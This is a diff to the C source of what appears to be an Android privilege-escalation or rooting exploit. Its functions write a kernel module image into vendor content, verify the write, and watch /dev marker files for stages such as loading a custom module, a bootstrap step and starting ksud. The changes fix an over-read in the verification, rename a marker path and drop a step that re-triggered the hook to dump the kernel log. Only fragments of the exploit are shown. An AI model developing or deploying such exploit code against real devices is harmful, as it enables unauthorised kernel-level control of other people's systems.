@@ -396,7 +396,10 @@ static int patch_ko(void) {
         int bad = 0;
         for (int ci = 0; ci < 3; ci++) {
             uint8_t got[16], want[16];
-            memcpy(want, ko->start + check_offs[ci], 16);
+            /* Compare against the zero-padded image actually written; reading
+             * 16 bytes from ko->start at len-16 would run past the incbin end
+             * when the module size is not a multiple of 16. */
+            memcpy(want, buf + check_offs[ci], 16);
             if (read_vendor_content((off_t)check_offs[ci], got) != 0) {
                 printf("verify[%zu]: read failed\n", check_offs[ci]); bad = 1; continue;
             }
@@ -612,7 +615,7 @@ static int exploit(void) {
         const char *msg;
         int         rc;
     } markers[] = {
-        { "/dev/dfg2",   "libc++: loading custom module",                    -1 },
+        { "/dev/dfg3",   "libc++: loading custom module",                    -1 },
         { "/dev/dfm0",  "kernel module: launching bootstrap",               -1 },
         { "/dev/dfm1",  "bootstrap: loading app preferences file",          -1 },
         { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed",           1 },
@@ -627,7 +630,6 @@ static int exploit(void) {
         { "/dev/dfme2", "ksud start: ERROR - ksud nonzero exit",             1 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
-    int retriggered = 0;
 
     for (int elapsed = 0; elapsed < 10000; elapsed += 10) {
         usleep(10000);
@@ -635,14 +637,6 @@ static int exploit(void) {
             if (!seen[j] && access(markers[j].path, F_OK) == 0) {
                 seen[j] = 1;
                 printf("%s\n", markers[j].msg);
-                if (j == 0 && !retriggered) {
-                    /* Second hook invocation dumps the kernel ring buffer to
-                     * /dev/dwkmsg (relabelled shell_data_file). */
-                    retriggered = 1;
-                    usleep(2500000);
-                    createOrphanProcess();
-                    usleep(1000000);
-                }
                 if (markers[j].rc >= 0) { rc = markers[j].rc; goto done; }
             }
         }
